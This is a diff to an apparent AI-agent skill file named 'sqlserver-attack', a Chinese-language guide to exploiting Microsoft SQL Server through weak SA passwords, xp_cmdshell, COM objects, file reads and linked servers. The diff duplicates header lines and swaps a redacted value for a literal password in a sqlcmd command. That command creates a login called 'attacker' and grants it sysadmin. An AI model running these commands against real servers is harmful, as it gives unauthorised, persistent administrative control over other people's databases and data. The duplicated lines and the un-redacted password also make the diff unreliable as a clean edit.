@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/sqlserver-attack/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/sqlserver-attack/SKILL.md on 2026-10-21 -->
+
 ---
 name: sqlserver-attack
 description: SQL Server 渗透测试与利用。当发现目标开放 1433 端口、SQL Server 允许远程连接（SA 弱口令）、需要从数据库提取数据或实现命令执行时使用。覆盖未授权访问、数据库枚举与导出、xp_cmdshell 命令执行、sp_OACreate COM 对象利用、BULK INSERT 文件读取、Linked Server 横向移动、SQL…
@@ -7,6 +9,9 @@ metadata:
   tags: "sqlserver,mssql,1433,sa,xp_cmdshell,sp_oacreate,linked-server,bulk-insert,sql-agent,存储过程"
   category: "exploit"
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/sqlserver-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/sqlserver-attack/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/sqlserver-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/sqlserver-attack/…')`，不要相对 `references/legacy/` 解析。
 
@@ -340,7 +345,7 @@ WHERE IS_SRVROLEMEMBER('sysadmin', name) = 1;"
 ```bash
 # 创建新登录并赋予 sysadmin
 sqlcmd -S TARGET -U sa -P 'password' -Q "
-CREATE LOGIN attacker WITH PASSWORD = '<REDACTED>';
+CREATE LOGIN attacker WITH PASSWORD = 'P@ssw0rd!';
 EXEC sp_addsrvrolemember 'attacker', 'sysadmin';"
 
 # IMPERSONATE 提权（检查并利用模拟权限）
